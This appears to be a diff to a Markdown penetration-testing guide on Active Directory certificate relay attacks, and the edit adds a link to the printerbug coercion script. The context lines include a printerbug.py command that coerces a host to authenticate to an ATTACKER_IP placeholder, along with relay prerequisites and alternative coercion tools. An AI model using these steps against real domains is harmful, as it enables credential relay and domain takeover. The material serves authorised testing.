@@ -507,7 +507,7 @@ python3 printerbug.py "$DOMAIN/$USER:$PASS@$COERCE_HOST" "$ATTACKER_IP"
 
 `--template` must fit the relayed account: `DomainController` for a DC (a DC is not in Domain Computers, so `Computer` fails), `Computer` for a member server/workstation, `User`/`KerberosAuthentication` for a user. "No certificate templates could be found" usually means the wrong template.
 
-The printer bug needs the `Printer Spooler` service on the victim and an authenticated trigger. Alternatives: [PetitPotam](https://github.com/topotam/PetitPotam) (MS-EFSR; unauthenticated against a DC, no Spooler needed), Coercer, DFSCoerce. The relay needs SMB signing not enforced on the inbound session and no EPA/channel binding on the CA's IIS endpoint; HTTPS without EPA is relayable too.
+The [printer bug](https://github.com/dirkjanm/krbrelayx/blob/master/printerbug.py) needs the `Printer Spooler` service on the victim and an authenticated trigger. Alternatives: [PetitPotam](https://github.com/topotam/PetitPotam) (MS-EFSR; unauthenticated against a DC, no Spooler needed), Coercer, DFSCoerce. The relay needs SMB signing not enforced on the inbound session and no EPA/channel binding on the CA's IIS endpoint; HTTPS without EPA is relayable too.
 
 ### 10.3 PFX → TGT with PKINIT
 
